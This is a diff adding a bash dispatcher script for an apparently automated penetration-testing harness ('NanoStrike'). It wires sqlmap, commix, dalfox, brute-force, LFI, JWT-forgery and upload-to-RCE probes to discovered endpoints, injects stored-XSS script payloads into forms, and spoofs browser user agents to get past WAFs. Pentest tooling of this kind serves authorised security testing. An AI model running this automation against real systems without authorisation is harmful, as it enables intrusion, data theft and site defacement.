@@ -1,0 +1,397 @@
+#!/usr/bin/env bash
+# NanoStrike arsenal adapter entrypoint.
+#   run-tool <binary> <adapter-name> <host>
+# Maps an arsenal adapter to a concrete tool invocation with low-noise defaults.
+# Scope / tier / approval are already enforced by the harness before we run.
+set -uo pipefail
+
+BIN="${1:-}"; ADAPTER="${2:-}"; HOST="${3:-}"
+
+if [ "$BIN" = "--help" ] || [ -z "$BIN" ]; then
+  echo "NanoStrike arsenal — run-tool <binary> <adapter> <host>"
+  echo "installed:"; command -v nmap httpx nuclei ffuf sqlmap sslscan dnsx curl 2>/dev/null
+  exit 0
+fi
+
+# Normalise a URL -> bare host for socket tools.
+bare_host() { echo "$1" | sed -E 's#^[a-zA-Z]+://##; s#/.*$##'; }
+BH="$(bare_host "$HOST")"
+
+# A URL form of the target. The engine passes the scope host, which may be a
+# bare host/IP (e.g. "10.0.0.5"); web adapters and the probes need a URL.
+case "$HOST" in
+  http://*|https://*) URL="$HOST" ;;
+  *)                  URL="http://$HOST/" ;;
+esac
+
+# Many real targets sit behind a WAF / mod_security rule that returns HTTP 406
+# (or 403) to non-browser User-Agents — the default sqlmap/httpx/curl agents are
+# blocked outright, so a scan sees an empty error page and finds nothing. Present
+# a realistic browser UA by default; override with NANOSTRIKE_USER_AGENT.
+UA="${NANOSTRIKE_USER_AGENT:-Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36}"
+
+# Generic authenticated-session support. Most real targets put their interesting
+# surface BEHIND a login, so an unauthenticated scan only ever sees the login
+# page. An operator supplies a session via NANOSTRIKE_COOKIE (e.g. "SID=abc; role=x")
+# — exactly like handing a pentester test credentials — and every web adapter
+# then scans as that session. This is generic auth config, nothing target-specific.
+COOKIE="${NANOSTRIKE_COOKIE:-}"
+# A reusable "-H Cookie: ..." arg array, empty when no cookie is configured.
+CK=()
+[ -n "$COOKIE" ] && CK=(-H "Cookie: $COOKIE")
+
+# ---------------------------------------------------------------------------
+# Deep endpoint discovery.
+#
+# Classic crawlers only follow links and HTML forms, so they miss the endpoints
+# a single-page app (Next.js/React) calls over fetch()/XHR at runtime — which is
+# exactly where API-backed injection points live (e.g. a tracking lookup). This
+# executes the page in headless Chromium, AUTO-FILLS AND SUBMITS forms (-aff) so
+# the real XHR fires, captures those API calls (-xhr), and also statically parses
+# JS bundles (-jc) for endpoint strings. Results (absolute URLs) go to $2.
+katana_discover() {
+  _t="$1"; _out="$2"; : > "$_out"
+  # Normalise the seed to a URL. Callers may pass a bare host/IP (optionally with
+  # a port, e.g. "10.0.0.5:3000"); katana given a scheme-less seed assumes https,
+  # which fails outright against a plaintext HTTP port and discovers nothing.
+  # Default to http:// when no scheme is present. Generic — no target specifics.
+  case "$_t" in http://*|https://*) : ;; *) _t="http://$_t/" ;; esac
+  # Host the engagement scopes this crawl to. Staying on the in-scope host is a
+  # Rules-of-Engagement requirement (never crawl or test an off-scope third
+  # party a page happens to link to) AND it stops an authenticated crawl from
+  # wandering off-site. `-fs fqdn` confines katana's crawl to this exact host.
+  _host="$(bare_host "$_t")"
+  # Regex-escaped host, used both to scope the SPA heuristic below and to scope
+  # the final discovered-URL list. Built once here.
+  _hre=$(printf '%s' "$_host" | sed 's/[.]/\\./g')
+  _onhost="^https?://([^/@]*@)?${_hre}([:/]|\$)"
+  if command -v katana >/dev/null 2>&1; then
+    # Static pass (default): parse HTML + JS bundles for endpoint strings. No
+    # browser, low memory — safe to run in the autonomous loop.
+    katana -u "$_t" -silent -d "${NANOSTRIKE_CRAWL_DEPTH:-3}" -c 10 -kf all -jc -fs fqdn \
+      -cos 'logout|signout|logoff|/destroy' \
+      -H "User-Agent: $UA" "${CK[@]}" 2>/dev/null >> "$_out" || true
+    # Decide whether a headless pass is warranted. A link/JS-string crawler
+    # cannot see the endpoints a single-page app calls over fetch()/XHR only
+    # after its framework boots — exactly where API-backed injection points sit.
+    # Detect that situation generically: the static crawl returned several script
+    # bundles but NO parameterised or API-looking routes, i.e. we have hit a
+    # JS-rendered shell whose real surface never appears in static markup. This
+    # heuristic names no target and fires for any such SPA. An operator can also
+    # force it (NANOSTRIKE_HEADLESS=1) or disable it (NANOSTRIKE_HEADLESS=0).
+    # Count only IN-SCOPE URLs: off-host CDNs/third parties a page references
+    # (e.g. an upstream RPC provider) must not mask the fact that the target's
+    # own markup exposes no API surface.
+    _js=$(grep -iE "$_onhost" "$_out" 2>/dev/null | grep -ciE '\.(m?js)(\?|$)'); _js=${_js:-0}
+    _api=$(grep -iE "$_onhost" "$_out" 2>/dev/null | grep -ciE '/(api|rest|graphql|rpc|v[0-9]+)/'); _api=${_api:-0}
+    _spa=0; [ "$_js" -ge 3 ] 2>/dev/null && [ "$_api" -eq 0 ] 2>/dev/null && _spa=1
+    # Headless pass: execute JS, auto-submit forms (-aff) and capture the
+    # resulting XHR/fetch endpoints. Heavy (spawns Chromium) so it runs only when
+    # forced on, or auto-triggered by the SPA heuristic above; never when the
+    # operator forced it off. Capped at low concurrency to bound memory.
+    if [ "${NANOSTRIKE_HEADLESS:-auto}" = "1" ] || { [ "${NANOSTRIKE_HEADLESS:-auto}" != "0" ] && [ "$_spa" = "1" ]; }; then
+      echo "[discovery] SPA/JS-app shell detected (js=$_js, api-paths=$_api) — escalating to headless XHR capture" >&2
+      katana -u "$_t" -silent -d "${NANOSTRIKE_CRAWL_DEPTH:-2}" -c "${NANOSTRIKE_HEADLESS_CONC:-2}" \
+        -kf all -jc -xhr -headless -no-sandbox -system-chrome -aff -timeout 20 -fs fqdn \
+        -cos 'logout|signout|logoff|/destroy' \
+        -H "User-Agent: $UA" "${CK[@]}" 2>/dev/null >> "$_out" || true
+    fi
+  fi
+  # historical URLs (often expose long-lived ?id=/api routes)
+  echo "$_host" | waybackurls 2>/dev/null >> "$_out" || true
+  # Enforce scope on the collected URLs too: keep only those on the in-scope
+  # host. Off-scope links a page references (CDNs, third parties) are dropped —
+  # discovered, never tested.
+  if [ -n "$_host" ]; then
+    _hre=$(printf '%s' "$_host" | sed 's/[.]/\\./g')
+    grep -iE "^https?://([^/@]*@)?${_hre}([:/]|$)" "$_out" > "${_out}.scoped" 2>/dev/null || true
+    mv "${_out}.scoped" "$_out" 2>/dev/null || true
+  fi
+  # Drop session-destroying links from the discovered set. Crawlers only need to
+  # AVOID FOLLOWING these (handled by -cos), but the probes FETCH every URL here,
+  # and fetching a logout/sign-out link would terminate the operator's auth
+  # session mid-scan and blind every subsequent test. Exclude them generically.
+  grep -ivE '(^|[/?&=._-])(logout|log-out|signout|sign-out|signoff|logoff|/destroy|session_?destroy|/exit)([/?&._-]|$)' \
+    "$_out" > "${_out}.noexit" 2>/dev/null || true
+  mv "${_out}.noexit" "$_out" 2>/dev/null || true
+  sort -u "$_out" -o "$_out" 2>/dev/null || true
+
+  # Generic form-parameter extraction. Many injectable params live in HTML forms
+  # whose action is "#" or empty — which link/JS crawlers do not turn into
+  # parameterised URLs. Parse the forms on the discovered pages (and the seed) to
+  # recover those params. GET forms are appended as ?param= URLs; POST forms go to
+  # a side file ($_out.post as "url<TAB>body") that the injection adapters consume.
+  : > "${_out}.post"
+  if command -v form-params >/dev/null 2>&1; then
+    PAGES=$( { echo "$_t"; grep -iE '^https?://' "$_out"; } | sed -E 's/\?.*$//' | sort -u | head -40 )
+    form-params $PAGES 2>/dev/null | while IFS= read -r ln; do
+      case "$ln" in
+        "GET "*)  printf '%s\n' "${ln#GET }" >> "$_out" ;;
+        "POST "*) printf '%s\n' "${ln#POST }" >> "${_out}.post" ;;
+      esac
+    done
+    sort -u "$_out" -o "$_out" 2>/dev/null || true
+    sort -u "${_out}.post" -o "${_out}.post" 2>/dev/null || true
+  fi
+}
+
+echo "== NanoStrike arsenal :: ${ADAPTER} (${BIN}) -> ${HOST} =="
+
+case "$BIN" in
+  httpx)        httpx -silent -u "$HOST" -title -status-code -tech-detect -server -H "User-Agent: $UA" "${CK[@]}" ;;
+  dnsx)         dnsx -silent -d "$BH" -a -aaaa -cname ;;
+  katana)       # Deep endpoint discovery (headless JS + form submit + XHR + JS parse).
+                DISC=/tmp/disc.txt; katana_discover "$HOST" "$DISC"
+                echo "[discovery] total endpoints: $(wc -l < "$DISC" 2>/dev/null || echo 0)"
+                echo "[discovery] parameterised endpoints:"
+                grep -E '\?[^=]+=' "$DISC" | sort -u | head -60
+                echo "[discovery] api / xhr endpoints:"
+                grep -iE '/(api|graphql|track|order|search|lookup|query|rpc|auth|login|user|v[0-9]+)/' "$DISC" | sort -u | head -60 ;;
+  nmap)         nmap -Pn -T3 --top-ports 100 -sV "$BH" ;;
+  masscan)      masscan "$BH" -p1-1024 --rate 1000 ;;
+  sslscan)      sslscan "$BH" ;;
+  nuclei)       # Each nuclei-backed adapter runs only its relevant template tags,
+                # against pre-cached templates, with update-check and interactsh
+                # disabled — so a probe finishes in seconds instead of timing out.
+                case "$ADAPTER" in
+                  nosqli-probe)     TAGS="nosqli,injection" ;;
+                  ssti-probe)       TAGS="ssti" ;;
+                  cmd-inject-probe) TAGS="rce,cmdi,injection" ;;
+                  xxe-probe)        TAGS="xxe" ;;
+                  ssrf-metadata)    TAGS="ssrf" ;;
+                  authz-matrix)     TAGS="auth-bypass,access,idor" ;;
+                  session-fixation) TAGS="session,auth" ;;
+                  oauth-flow-audit) TAGS="oauth,auth" ;;
+                  cors-audit)       TAGS="cors" ;;
+                  header-audit)     TAGS="misconfig,exposure,security-headers" ;;
+                  cookie-audit)     TAGS="cookie,misconfig" ;;
+                  *)                TAGS="misconfig,exposure" ;;
+                esac
+                NT=/opt/nuclei-templates; TARG=""; [ -d "$NT" ] && TARG="-t $NT"
+                nuclei -silent -u "$HOST" $TARG -tags "$TAGS" \
+                  -severity low,medium,high,critical \
+                  -H "User-Agent: $UA" \
+                  -duc -ni -timeout 8 -c 50 -rl 100 ;;
+  ffuf)         WL=/usr/share/seclists/Discovery/Web-Content/common.txt; [ -f "$WL" ] || WL=/usr/local/share/wordlist.txt; ffuf -u "${HOST%/}/FUZZ" -w "$WL" -H "User-Agent: $UA" -mc 200,204,301,302,401,403 -rate 50 -s ;;
+  sqlmap)       # Discover and test parameters/forms rather than only the bare URL,
+                # spoof a browser UA (the default sqlmap UA is WAF-blocked), and use
+                # a higher-but-still-safe level/risk so cookie/header and OR/time-based
+                # injections are reached. Tune with NANOSTRIKE_SQLMAP_*.
+                SQLI_LEVEL="${NANOSTRIKE_SQLMAP_LEVEL:-3}"; SQLI_RISK="${NANOSTRIKE_SQLMAP_RISK:-2}"
+                # APIs commonly return 404/403 *status* with a meaningful JSON body
+                # (e.g. {"error":"not_found"}); sqlmap aborts on "page not found" by
+                # default, so tell it to keep testing those parameters anyway.
+                SQLI_IGNORE="${NANOSTRIKE_SQLMAP_IGNORE_CODE:-404,403,500}"
+                COMMON="--batch --random-agent --level=$SQLI_LEVEL --risk=$SQLI_RISK --technique=BEUSTQ --threads=4 --ignore-code=$SQLI_IGNORE"
+                EXTRA=""
+                [ -n "${NANOSTRIKE_SQLMAP_DATA:-}" ]   && EXTRA="$EXTRA --data=$NANOSTRIKE_SQLMAP_DATA"
+                SQLI_COOKIE="${NANOSTRIKE_SQLMAP_COOKIE:-$COOKIE}"
+                [ -n "$SQLI_COOKIE" ] && EXTRA="$EXTRA --cookie=$SQLI_COOKIE"
+                case "$HOST" in
+                  *\?*)
+                    # Explicit parameterised endpoint — test it directly.
+                    sqlmap -u "$HOST" $COMMON $EXTRA ;;
+                  *)
+                    # Bare host: injectable endpoints are often an API the SPA calls
+                    # over XHR and that is NOT linked from a static homepage. Use deep
+                    # discovery (headless JS exec + form submit + XHR capture + JS
+                    # parse + wayback) to surface those endpoints, then test every
+                    # parameterised one. Also crawl + test HTML forms as a backstop.
+                    DISC=/tmp/disc.txt; URLS=/tmp/sqli_targets.txt
+                    katana_discover "$HOST" "$DISC"
+                    grep -E '\?[^=]+=' "$DISC" | sort -u | head -100 > "$URLS" || true
+                    FOUND=$(wc -l < "$URLS" 2>/dev/null || echo 0)
+                    echo "[discovery] $FOUND parameterised endpoint(s) found (katana+xhr+wayback)"
+                    grep -iE '/(api|graphql|track|order|search|lookup|query|v[0-9]+)/' "$DISC" | sort -u | head -20 | sed 's/^/[discovery] api> /'
+                    if [ "$FOUND" -gt 0 ]; then
+                      sqlmap -m "$URLS" $COMMON $EXTRA
+                    fi
+                    # Test discovered POST forms (url<TAB>body) individually.
+                    if [ -s "${DISC}.post" ]; then
+                      PN=$(wc -l < "${DISC}.post"); echo "[discovery] $PN POST form(s) to test"
+                      while IFS="$(printf '\t')" read -r purl pbody; do
+                        [ -n "$purl" ] && sqlmap -u "$purl" --data="$pbody" $COMMON $EXTRA
+                      done < "${DISC}.post"
+                    fi
+                    echo "[discovery] crawling live site + testing forms"
+                    sqlmap -u "$HOST" --crawl=2 --crawl-exclude='logout|signout' --forms $COMMON $EXTRA ;;
+                esac ;;
+  dalfox)       # XSS: discover GET+POST form params generically, then test each.
+                DCK=(); [ -n "$COOKIE" ] && DCK=(--cookie "$COOKIE")
+                case "$HOST" in
+                  *\?*) dalfox url "$HOST" --silence --skip-mining-dom --user-agent "$UA" "${DCK[@]}" ;;
+                  *)
+                    DISC=/tmp/disc_x.txt; katana_discover "$HOST" "$DISC"
+                    GN=$(grep -cE '\?[^=]+=' "$DISC" 2>/dev/null || echo 0)
+                    echo "[discovery] $GN GET param URL(s) for XSS"
+                    # Reflected + DOM: dalfox with DOM analysis on every GET param URL.
+                    grep -E '\?[^=]+=' "$DISC" | sort -u | head -60 | while IFS= read -r u; do
+                      dalfox url "$u" --silence --deep-domxss --mining-dom --user-agent "$UA" "${DCK[@]}"
+                    done
+                    # Reflected on POST forms.
+                    if [ -s "${DISC}.post" ]; then
+                      while IFS="$(printf '\t')" read -r purl pbody; do
+                        [ -n "$purl" ] && dalfox url "$purl" --data "$pbody" --silence --user-agent "$UA" "${DCK[@]}"
+                      done < "${DISC}.post"
+                    fi
+                    # Stored XSS (generic store-then-retrieve): inject a uniquely
+                    # marked script payload through each POST form, then re-fetch
+                    # every discovered page and see if the marker comes back
+                    # UNescaped. No target knowledge — pure submit/observe.
+                    if [ -s "${DISC}.post" ]; then
+                      MARK="nssx$(date +%s)$$"
+                      PAY="<script>/*${MARK}*/</script>"
+                      while IFS="$(printf '\t')" read -r purl pbody; do
+                        [ -z "$purl" ] && continue
+                        inj=$(printf '%s' "$pbody" | sed -E "s/=[^&]*/=${MARK}${PAY}/g")
+                        curl -s -o /dev/null -A "$UA" "${CK[@]}" --data "$inj" "$purl" 2>/dev/null || true
+                      done < "${DISC}.post"
+                      PAGES=$( { echo "$URL"; grep -iE '^https?://' "$DISC"; } | sed -E 's/\?.*$//' | sort -u | head -60 )
+                      for pg in $PAGES; do
+                        if curl -s -A "$UA" "${CK[@]}" "$pg" 2>/dev/null | grep -qF "$PAY"; then
+                          echo "[PROVEN] Stored XSS: injected <script> marker ${MARK} reflected UNESCAPED at ${pg}"
+                        fi
+                      done
+                    fi ;;
+                esac ;;
+  commix)       # OS command injection: discover GET+POST form params generically,
+                # then let commix find and exploit any injectable one. Target-agnostic.
+                CMX=(--batch --random-agent); [ -n "$COOKIE" ] && CMX+=(--cookie="$COOKIE")
+                case "$HOST" in
+                  *\?*) commix --url="$HOST" "${CMX[@]}" ;;
+                  *)
+                    DISC=/tmp/disc_cm.txt; katana_discover "$HOST" "$DISC"
+                    CN=$(grep -cE '\?[^=]+=' "$DISC" 2>/dev/null || echo 0)
+                    echo "[discovery] $CN GET + $([ -s "${DISC}.post" ] && wc -l < "${DISC}.post" || echo 0) POST target(s) for cmd-injection"
+                    grep -E '\?[^=]+=' "$DISC" | sort -u | head -40 | while IFS= read -r u; do
+                      commix --url="$u" "${CMX[@]}"
+                    done
+                    if [ -s "${DISC}.post" ]; then
+                      while IFS="$(printf '\t')" read -r purl pbody; do
+                        [ -n "$purl" ] && commix --url="$purl" --data="$pbody" "${CMX[@]}"
+                      done < "${DISC}.post"
+                    fi ;;
+                esac ;;
+  csrf-audit)   # CSRF: discover pages, flag state-changing forms with no token.
+                DISC=/tmp/disc_csrf.txt; katana_discover "$URL" "$DISC"
+                PAGES=$( { echo "$URL"; grep -iE '^https?://' "$DISC"; } | sed -E 's/\?.*$//' | sort -u | head -60 )
+                printf '%s\n' "$PAGES" | xargs -r csrf-audit ;;
+  session-audit) # Weak session IDs: sample tokens from discovered endpoints.
+                DISC=/tmp/disc_sess.txt; katana_discover "$URL" "$DISC"
+                PAGES=$( { echo "$URL"; grep -iE '^https?://' "$DISC"; } | sed -E 's/\?.*$//' | sort -u | head -30 )
+                printf '%s\n' "$PAGES" | xargs -r session-audit ;;
+  upload-probe) # File upload -> RCE: discover upload forms and exploit them.
+                DISC=/tmp/disc_up.txt; katana_discover "$URL" "$DISC"
+                PAGES=$( { echo "$URL"; grep -iE '^https?://' "$DISC"; } | sed -E 's/\?.*$//' | sort -u | head -60 )
+                printf '%s\n' "$PAGES" | xargs -r upload-probe ;;
+  brute-probe)  # Brute force: find login form(s) and test generic credentials.
+                DISC=/tmp/disc_bf.txt; katana_discover "$URL" "$DISC"
+                PAGES=$( { echo "$URL"; grep -iE '^https?://' "$DISC"; } | sed -E 's/\?.*$//' | sort -u | head -40 )
+                printf '%s\n' "$PAGES" | xargs -r brute-probe ;;
+  lfi-probe)    # File inclusion / path traversal: discover params generically,
+                # then fuzz each with universal traversal + php://filter payloads.
+                case "$HOST" in
+                  *\?*) lfi-probe "$HOST" ;;
+                  *)
+                    DISC=/tmp/disc_lfi.txt; katana_discover "$URL" "$DISC"
+                    GP=$(grep -E '\?[^=]+=' "$DISC" | sort -u | head -60)
+                    LN=$(printf '%s\n' "$GP" | grep -c . ); echo "[discovery] $LN GET param URL(s) for LFI"
+                    [ -n "$GP" ] && printf '%s\n' "$GP" | xargs -r lfi-probe
+                    [ -s "${DISC}.post" ] && lfi-probe < "${DISC}.post" ;;
+                esac ;;
+  domxss-probe) # DOM-based XSS (SPA): render the app in headless Chromium,
+                # discover its client-side routes + params, inject universal
+                # canaries and confirm execution. Catches sinks that never appear
+                # in an HTTP response, so a response-only scanner misses them.
+                # The probe self-discovers routes (rendered DOM) and params (JS
+                # bundle mining), so this only needs a CHEAP static crawl to hand
+                # it any extra server-side param URLs — no second headless pass.
+                DISC=/tmp/disc_dom.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                GP=$(grep -E '\?[^=]+=' "$DISC" | sort -u | head -60)
+                GN=$(printf '%s\n' "$GP" | grep -c .); echo "[discovery] $GN static GET param URL(s) handed to DOM-XSS probe"
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                domxss-probe "$URL" $GP ;;
+  api-inject-probe) # REST/JSON API injection (SQLi auth-bypass): mine the app's
+                # JS bundles for auth endpoints, differential-test them. HTTP-only,
+                # so a cheap static crawl is all the extra context it needs.
+                DISC=/tmp/disc_api.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                api-inject-probe "$URL" $EP $(openapi-paths "$URL" 2>/dev/null) ;;
+  nosqli-probe) # NoSQL operator injection: auth-bypass via operator objects in
+                # credential fields, and query result-broadening via bracket
+                # operators on discovered params. HTTP-only, non-destructive
+                # (GET + login-style POST only). The probe mines JS bundles for
+                # auth endpoints itself and filters the crawl for query URLs, so
+                # a cheap static crawl is all the extra context it needs.
+                DISC=/tmp/disc_nosql.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                nosqli-probe "$URL" $EP $(openapi-paths "$URL" 2>/dev/null) ;;
+  waybackurls)  echo "$BH" | waybackurls ;;
+  whatweb)      whatweb --user-agent="$UA" "$HOST" ;;
+  nikto)        nikto -host "$HOST" -useragent "$UA" -maxtime 60s ;;
+  trufflehog)   if [ -d /src ]; then trufflehog filesystem /src --no-update --json 2>/dev/null; else echo "[adapter] no /src mounted — set NANOSTRIKE_SOURCE_DIR to scan a checkout."; fi ;;
+  semgrep)      if [ -d /src ]; then semgrep --config auto --quiet --json /src 2>/dev/null; else echo "[adapter] no /src mounted — set NANOSTRIKE_SOURCE_DIR to scan a checkout."; fi ;;
+  grype)        if [ -d /src ]; then grype dir:/src -o table 2>/dev/null; else grype "$HOST" -o table 2>/dev/null; fi ;;
+  curl)         curl -sS -i --max-time 20 -A "$UA" -H 'Accept: text/html,application/xhtml+xml' "${CK[@]}" "$HOST" | head -40 ;;
+  interactsh-client) echo "[adapter] OOB canary requires an interactsh listener/server; supply one via operator infra." ;;
+  jwt-tamper)   # JWT signature-bypass / forgery: alg:none, no-verify, RS256->HS256
+                # key confusion, weak HMAC secret. Needs one valid token to tamper
+                # (engagement auth via NANOSTRIKE_JWT or NANOSTRIKE_COOKIE -- the generic
+                # "operator supplies auth" model; with none it makes no claim). A
+                # cheap static crawl supplies gated oracle-endpoint candidates.
+                DISC=/tmp/disc_jwt.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                jwt-tamper "$URL" $EP $(openapi-paths "$URL" 2>/dev/null) ;;
+  jwt_tool)     echo "[adapter] legacy alias — use the 'jwt-tamper' adapter (generic probe)." ;;
+  idor-probe)   # IDOR / BOLA (broken object-level authz): with one engagement
+                # token (NANOSTRIKE_JWT/NANOSTRIKE_COOKIE), confirm the caller's own
+                # object then prove a neighbouring id leaks another principal's.
+                # GET-only, non-destructive. Cheap static crawl supplies collection
+                # candidates (the probe also JS-mines them itself).
+                DISC=/tmp/disc_idor.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                idor-probe "$URL" $EP $(openapi-paths "$URL" 2>/dev/null) ;;
+  filter-bypass) # Static-file extension-filter / null-byte bypass: find a served
+                # directory, then reach filter-blocked (403) files via null-byte /
+                # double-encoded allowed-extension suffixes. GET-only. A cheap
+                # static crawl supplies served-directory candidates (the probe also
+                # parses an open directory listing itself).
+                DISC=/tmp/disc_fb.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                filter-bypass "$URL" $EP ;;
+  graphql-probe) # GraphQL audit: discover the GraphQL endpoint, prove
+                # introspection + field-suggestion exposure, then schema-driven,
+                # non-destructive injection on Query fields (benign echo marker for
+                # command injection, a quote for SQLi). A cheap static crawl hands
+                # it any discovered /graphql-looking URLs; it also tries the
+                # conventional GraphQL paths itself.
+                DISC=/tmp/disc_gql.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                graphql-probe "$URL" $EP ;;
+  api-exposure-probe) # Excessive data exposure: GET each discovered endpoint
+                # UNauthenticated and flag secret fields (password/token/key/...) in
+                # the response. Endpoints come from a cheap crawl + the OpenAPI spec.
+                DISC=/tmp/disc_exp.txt
+                NANOSTRIKE_HEADLESS=0 katana_discover "$URL" "$DISC"
+                EP=$(sort -u "$DISC" 2>/dev/null | head -200)
+                # shellcheck disable=SC2086 — intentional word-split of URL list.
+                api-exposure-probe "$URL" $EP $(openapi-paths "$URL" 2>/dev/null) ;;
+  internal)     echo "[adapter] handled in-harness (no external tool)." ;;
+  hydra|ysoserial|metasploit|linpeas|chisel|sliver)
+                echo "[adapter] '$BIN' is a Tier-3 exploitation tool. Invoke explicitly with operator-supplied parameters.";
+                command -v "$BIN" >/dev/null 2>&1 && echo "present: $(command -v "$BIN")" || echo "install via PROFILE=full build." ;;
+  *)            if command -v "$BIN" >/dev/null 2>&1; then "$BIN" "$HOST"; else echo "unknown binary: $BIN"; exit 2; fi ;;
+esac
